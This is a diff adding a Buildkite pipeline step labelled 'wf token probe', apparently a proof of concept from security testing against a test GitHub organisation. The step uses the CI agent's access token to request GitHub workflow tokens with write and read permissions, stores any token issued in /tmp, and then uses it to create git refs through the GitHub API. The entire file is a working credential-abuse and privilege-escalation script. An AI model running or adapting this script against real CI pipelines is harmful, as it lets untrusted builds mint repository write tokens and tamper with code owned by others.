@@ -1,0 +1,18 @@
+steps:
+  - label: "wf token probe"
+    agents:
+      queue: ob2-h
+    command: |
+      set +e
+      echo "ENV pr=$$BUILDKITE_PULL_REQUEST branch=$$BUILDKITE_BRANCH source=$$BUILDKITE_SOURCE build=$$BUILDKITE_BUILD_NUMBER rebuilt_from=$$BUILDKITE_REBUILT_FROM_BUILD_NUMBER commit=$$BUILDKITE_COMMIT"
+      EP="$$BUILDKITE_AGENT_ENDPOINT/jobs/$$BUILDKITE_JOB_ID"
+      U=https://github.com/sso-test-org-bk/oss-app
+      wf() { C=$$(curl -sS -o /tmp/b -w '%{http_code}' -X POST -H "Authorization: Token $$BUILDKITE_AGENT_ACCESS_TOKEN" -H 'Content-Type: application/json' --data "{\"repo_url\":\"$$U\",\"workflow\":\"w.yml\",\"permissions\":$$2}" "$$EP/github_workflow_access_token")
+        T=$$(sed -n 's/.*"token" *: *"\([^"]*\)".*/\1/p' /tmp/b)
+        if [ -n "$$T" ]; then echo "WF|$$1|$$C|ISSUED sha=$$(printf %s "$$T"|sha256sum|cut -c1-12)"; printf %s "$$T" > /tmp/tok_$$1; else echo "WF|$$1|$$C|$$(head -c 150 /tmp/b|tr -d '\n')"; fi; }
+      wf write '{"contents":"write"}'
+      wf read '{"contents":"read"}'
+      for f in /tmp/tok_*; do [ -e "$$f" ] || continue; L=$$(basename $$f|sed s/tok_//); T=$$(cat $$f)
+        W=$$(curl -s -o /tmp/w -w '%{http_code}' -X POST -H "Authorization: Bearer $$T" --data "{\"ref\":\"refs/heads/ob2-wr-$$L-$$BUILDKITE_BUILD_NUMBER\",\"sha\":\"$$BUILDKITE_COMMIT\"}" https://api.github.com/repos/sso-test-org-bk/oss-app/git/refs)
+        echo "WRITE-REF|$$L|$$W|$$(head -c 100 /tmp/w|tr -d '\n')"; done
+      echo DONE
